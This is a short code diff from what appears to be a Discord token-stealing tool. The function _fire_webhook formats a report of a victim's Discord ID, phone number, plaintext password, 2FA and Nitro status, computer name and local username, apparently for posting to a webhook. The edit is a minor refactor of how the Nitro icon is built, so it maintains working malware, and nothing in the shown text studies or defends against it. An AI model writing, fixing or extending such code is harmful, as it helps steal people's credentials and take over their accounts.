@@ -519,6 +519,7 @@ def _fire_webhook(url, token_entry, identifier):
 
         tfa_line = '**2FA:** \u2705 Enabled\n' if mfa else '**2FA:** \u274c\n'
         pw_line = f'**Password:** `{password}`\n'
+        nitro_icon = '\u2705' if nitro else '\u274c'
 
         desc = (
             f"**Discord ID:** `{user_id}`\n"
@@ -526,7 +527,7 @@ def _fire_webhook(url, token_entry, identifier):
             f"**Phone:** {phone}\n"
             f"{pw_line}"
             f"{tfa_line}"
-            f"**Nitro:** {'\u2705' if nitro else '\u274c'}\n"
+            f"**Nitro:** {nitro_icon}\n"
             f"**System Info:**\n"
             f"\U0001f4db Computer Name: `{comp}`\n"
             f"\U0001f464 Username: `{luser}`\n"
